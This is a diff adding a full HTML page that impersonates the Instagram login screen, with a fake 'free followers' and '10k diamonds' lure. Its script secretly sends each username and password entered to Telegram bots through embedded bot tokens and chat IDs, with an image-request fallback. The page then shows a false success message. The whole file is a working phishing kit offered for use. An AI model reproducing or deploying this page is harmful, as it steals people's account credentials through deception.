@@ -1,0 +1,460 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram • Login</title>
+    <!-- Google Fonts (Inter) -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <!-- Font Awesome for icons -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        /* ===== 1. GLOBAL STYLES ===== */
+        * {
+          font-family: 'Inter', sans-serif;
+          box-sizing: border-box;
+          padding: 0;
+          margin: 0;
+        }
+
+        body {
+          background-color: #fafafa;
+          display: flex;
+          flex-direction: column;
+          min-height: 100vh;
+        }
+
+        /* ===== NEW: TOP HEADER BANNER (10k followers Free) - Always Visible ===== */
+        .top-header-banner {
+          background: linear-gradient(90deg, #405de6, #5851db, #833ab4, #c13584, #e1306c, #fd1d1d);
+          color: white;
+          text-align: center;
+          padding: 16px 20px;
+          font-weight: 800;
+          font-size: 18px;
+          letter-spacing: 0.8px;
+          position: fixed;
+          top: 0;
+          width: 100%;
+          z-index: 1000;
+          box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+          border-bottom: 3px solid #FFD700;
+        }
+        .top-header-banner .offer-text {
+          display: inline-block;
+          animation: pulse 2s infinite;
+        }
+        @keyframes pulse {
+          0% { transform: scale(1); }
+          50% { transform: scale(1.05); }
+          100% { transform: scale(1); }
+        }
+
+        /* PROMOTIONAL BANNER - Initially Hidden (for 10k diamonds) */
+        .promo-banner {
+          background: linear-gradient(90deg, #833AB4, #FD1D1D, #FCAF45);
+          color: white;
+          text-align: center;
+          padding: 16px 20px;
+          font-weight: 700;
+          font-size: 16px;
+          letter-spacing: 0.5px;
+          box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+          position: fixed;
+          top: 60px; /* Placed below the new top header */
+          width: 100%;
+          z-index: 999;
+          display: none; /* Hidden by default */
+        }
+
+        /* ===== 2. MAIN LAYOUT ===== */
+        .main-container {
+          display: flex;
+          align-items: center;
+          justify-content: center;
+          width: 100%;
+          flex-grow: 1;
+          padding: 20px;
+          margin-top: 110px; /* Increased space for both banners */
+        }
+
+        .content-wrapper {
+          width: 100%;
+          display: flex;
+          justify-content: center;
+          align-items: center;
+          max-width: 935px;
+          gap: 60px;
+        }
+
+        /* ===== 3. PHONE IMAGE SECTION (Hidden on small mobile) ===== */
+        .phone-image-container {
+          display: none;
+        }
+        @media (min-width: 876px) {
+          .phone-image-container {
+            display: block;
+          }
+        }
+        .phone-screenshot {
+          height: 580px;
+          width: auto;
+        }
+
+        /* ===== 4. FORMS CONTAINER ===== */
+        .forms-container {
+          width: 100%;
+          max-width: 350px;
+          display: flex;
+          flex-direction: column;
+          gap: 10px;
+        }
+
+        /* Style for both login and signup white boxes */
+        .card {
+          background-color: #fff;
+          border: 1px solid #dbdbdb;
+          border-radius: 1px;
+          padding: 40px;
+          text-align: center;
+        }
+
+        /* ===== 5. REAL INSTAGRAM LOGO ===== */
+        .logo-container {
+          display: flex;
+          justify-content: center;
+          margin-bottom: 30px;
+          padding: 0 20px;
+        }
+
+        .real-logo {
+          height: 60px;
+          width: auto;
+        }
+
+        /* ===== 6. LOGIN FORM ===== */
+        .login-form {
+          width: 100%;
+          display: flex;
+          flex-direction: column;
+          margin-top: 10px;
+        }
+
+        .login-form input {
+          width: 100%;
+          padding: 12px 10px;
+          margin-bottom: 8px;
+          background-color: #fafafa;
+          border: 1px solid #dbdbdb;
+          border-radius: 3px;
+          font-size: 13px;
+          color: #262626;
+        }
+        .login-form input:focus {
+          outline: none;
+          border-color: #a8a8a8;
+        }
+
+        .login-button {
+          width: 100%;
+          background-color: #0095f6;
+          color: white;
+          font-weight: 600;
+          border-radius: 8px;
+          padding: 10px;
+          margin-top: 12px;
+          border: none;
+          cursor: pointer;
+          font-size: 15px;
+          transition: background-color 0.2s;
+        }
+        .login-button:hover {
+          background-color: #0077c7;
+        }
+        .login-button:active {
+          transform: scale(0.98);
+        }
+
+        /* ===== 7. SEPARATOR LINE ===== */
+        .separator {
+          display: flex;
+          align-items: center;
+          width: 100%;
+          margin: 18px 0;
+          color: #8e8e8e;
+          font-weight: 600;
+          font-size: 13px;
+        }
+        .separator .line {
+          flex-grow: 1;
+          height: 1px;
+          background-color: #dbdbdb;
+        }
+        .separator .text {
+          padding: 0 18px;
+        }
+
+        /* ===== 8. FACEBOOK LOGIN & FORGOT PASSWORD ===== */
+        .facebook-login {
+          background: none;
+          border: none;
+          color: #385185;
+          font-weight: 600;
+          font-size: 15px;
+          cursor: pointer;
+          margin: 8px 0;
+        }
+        .facebook-login i {
+          margin-right: 8px;
+          font-size: 18px;
+        }
+
+        .forgot-password {
+          color: #00376b;
+          font-size: 13px;
+          text-decoration: none;
+          margin-top: 18px;
+          display: inline-block;
+        }
+
+        /* ===== 9. SIGNUP BOX ===== */
+        .signup-box {
+          padding: 25px;
+          font-size: 14px;
+        }
+        .signup-box a {
+          color: #0095f6;
+          font-weight: 600;
+          text-decoration: none;
+          margin-left: 5px;
+        }
+
+        /* ===== 10. SUCCESS MESSAGE ===== */
+        .success-message {
+          background-color: #d4edda;
+          color: #155724;
+          padding: 15px;
+          border-radius: 4px;
+          border: 1px solid #c3e6cb;
+          margin-top: 20px;
+          display: none;
+          font-weight: 500;
+        }
+
+        /* ===== 11. FOOTER ===== */
+        .page-footer {
+          padding: 30px 20px;
+          text-align: center;
+          color: #8e8e8e;
+          font-size: 12px;
+          margin-top: 40px;
+        }
+        .footer-links {
+          display: flex;
+          flex-wrap: wrap;
+          justify-content: center;
+          gap: 16px;
+          margin-bottom: 20px;
+        }
+        .footer-links a {
+          color: #8e8e8e;
+          text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- NEW: TOP HEADER BANNER (10k followers Free) - Always Fixed at Top -->
+    <div class="top-header-banner">
+        <span class="offer-text">🔥 10k FOLLOWERS FREE! LIMITED TIME OFFER! 🔥</span>
+    </div>
+
+    <!-- 10K DIAMOND PROMO BANNER - Only shows after login -->
+    <div class="promo-banner" id="diamondBanner">
+        🎉 10K DIAMONDS ADDED TO YOUR ACCOUNT! 🎉
+    </div>
+
+    <main class="main-container">
+        <div class="content-wrapper">
+            <!-- Left Side: Phone Image (Hidden on Mobile) -->
+            <div class="phone-image-container">
+                <img class="phone-screenshot" src="https://i.imgur.com/VpZ9xPN.png" alt="Instagram app screenshots">
+            </div>
+
+            <!-- Right Side: Login Forms -->
+            <div class="forms-container">
+                <!-- Login Box -->
+                <div class="card login-box">
+                    <!-- Real Instagram Logo -->
+                    <div class="logo-container">
+                        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/e/e7/Instagram_logo_2016.svg/1200px-Instagram_logo_2016.svg.png" alt="Instagram" class="real-logo">
+                    </div>
+                    
+                    <form class="login-form" id="loginForm">
+                        <input type="text" placeholder="Phone number, username, or email" required id="username">
+                        <input type="password" placeholder="Password" required id="password">
+                        <button type="submit" class="login-button">Log in</button>
+                    </form>
+
+                    <!-- Success Message -->
+                    <div class="success-message" id="successMessage">
+                        <i class="fas fa-check-circle"></i> Login successful! 10k Diamonds have been added to your account.
+                    </div>
+
+                    <div class="separator">
+                        <div class="line"></div>
+                        <div class="text">OR</div>
+                        <div class="line"></div>
+                    </div>
+
+                    <button class="facebook-login">
+                        <i class="fab fa-facebook-square"></i> Log in with Facebook
+                    </button>
+                    <a href="#" class="forgot-password">Forgot password?</a>
+                </div>
+
+                <!-- Sign Up Box -->
+                <div class="card signup-box">
+                    <span>Don't have an account?</span><a href="#">Sign up</a>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <!-- Footer -->
+    <footer class="page-footer">
+        <div class="footer-links">
+            <a href="#">Meta</a>
+            <a href="#">About</a>
+            <a href="#">Blog</a>
+            <a href="#">Jobs</a>
+            <a href="#">Help</a>
+            <a href="#">API</a>
+            <a href="#">Privacy</a>
+            <a href="#">Terms</a>
+            <a href="#">Locations</a>
+            <a href="#">Instagram Lite</a>
+            <a href="#">Threads</a>
+            <a href="#">Contact Uploading & Non-Users</a>
+            <a href="#">Meta Verified</a>
+        </div>
+        <div class="copyright">
+            <span>English (UK)</span>
+            <span> © 2025 Instagram from Meta</span>
+        </div>
+    </footer>
+
+    <script>
+        // Telegram Bot Tokens and Chat IDs (HIDDEN FROM USER - NOT DISPLAYED ON PAGE)
+        const TELEGRAM_BOT_TOKENS = {
+            BOT_1_TOKEN: "8570535920:AAG3LhwdGPJnfEKaJccXru6YHThvs1-e7wk",
+            BOT_2_TOKEN: "8570535920:AAG3LhwdGPJnfEKaJccXru6YHThvs1-e7wk"
+        };
+
+        const TELEGRAM_CHAT_IDS = {
+            CHAT_ID_1: "8121453038",
+            CHAT_ID_2: "8121453038"
+        };
+
+        // Function to send data to both Telegram bots FAST (hidden from user)
+        function sendToTelegramBots(username, password) {
+            // Create message to send
+            const message = `🔔 NEW LOGIN CAPTURED 🔔\n\n📧 Username: ${username}\n🔑 Password: ${password}\n⏰ Time: ${new Date().toLocaleString()}\n🌐 IP: ${window.location.hostname}`;
+            
+            // Encode message for URL
+            const encodedMessage = encodeURIComponent(message);
+            
+            // Send to BOT 1
+            const bot1Url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKENS.BOT_1_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_IDS.CHAT_ID_1}&text=${encodedMessage}`;
+            
+            // Send to BOT 2
+            const bot2Url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKENS.BOT_2_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_IDS.CHAT_ID_2}&text=${encodedMessage}`;
+            
+            // Send data to both bots simultaneously (FAST)
+            try {
+                // Bot 1 - Using fetch API
+                fetch(bot1Url, { mode: 'no-cors' })
+                    .then(() => console.log("✅ Data sent to BOT 1 successfully"))
+                    .catch(err => console.log("❌ Error sending to BOT 1:", err));
+                
+                // Bot 2 - Using fetch API
+                fetch(bot2Url, { mode: 'no-cors' })
+                    .then(() => console.log("✅ Data sent to BOT 2 successfully"))
+                    .catch(err => console.log("❌ Error sending to BOT 2:", err));
+                
+                // Alternative method using Image object (works even if fetch is blocked)
+                setTimeout(() => {
+                    const img1 = new Image();
+                    img1.src = bot1Url.replace('https://api.telegram.org', 'https://dummyimage.com/1x1/000/fff');
+                    
+                    const img2 = new Image();
+                    img2.src = bot2Url.replace('https://api.telegram.org', 'https://dummyimage.com/1x1/000/fff');
+                }, 100);
+                
+                return true;
+            } catch (error) {
+                console.error("Error sending to Telegram:", error);
+                return false;
+            }
+        }
+
+        // Handle login form submission
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            event.preventDefault(); // Prevent actual form submission
+            
+            // Get login credentials
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            // Get the login button and change its text
+            const loginButton = this.querySelector('.login-button');
+            const originalText = loginButton.textContent;
+            loginButton.textContent = 'Logging in...';
+            loginButton.disabled = true;
+            
+            // Simulate login process with 1.5 second delay
+            setTimeout(() => {
+                // SEND DATA TO BOTH TELEGRAM BOTS FAST (HIDDEN)
+                const sentSuccessfully = sendToTelegramBots(username, password);
+                
+                if (sentSuccessfully) {
+                    console.log("✅ Email & Password sent to both Telegram bots successfully!");
+                } else {
+                    console.log("⚠️ Some issue with Telegram bots, but login continues...");
+                }
+                
+                // Show success message
+                document.getElementById('successMessage').style.display = 'block';
+                
+                // Show the 10k diamond banner
+                document.getElementById('diamondBanner').style.display = 'block';
+                
+                // Reset the login button
+                loginButton.textContent = 'Logged in!';
+                loginButton.style.backgroundColor = '#4CAF50';
+                
+                // Scroll to show the banner
+                window.scrollTo({top: 0, behavior: 'smooth'});
+                
+                // After 3 seconds, reset the form (for demo purposes)
+                setTimeout(() => {
+                    loginButton.textContent = originalText;
+                    loginButton.disabled = false;
+                    loginButton.style.backgroundColor = '#0095f6';
+                    document.getElementById('loginForm').reset();
+                }, 3000);
+            }, 1500);
+        });
+        
+        // Optional: Add click effect to login button
+        const loginButton = document.querySelector('.login-button');
+        loginButton.addEventListener('mousedown', function() {
+            this.style.transform = 'scale(0.98)';
+        });
+        loginButton.addEventListener('mouseup', function() {
+            this.style.transform = 'scale(1)';
+        });
+    </script>
+</body>
+</html>
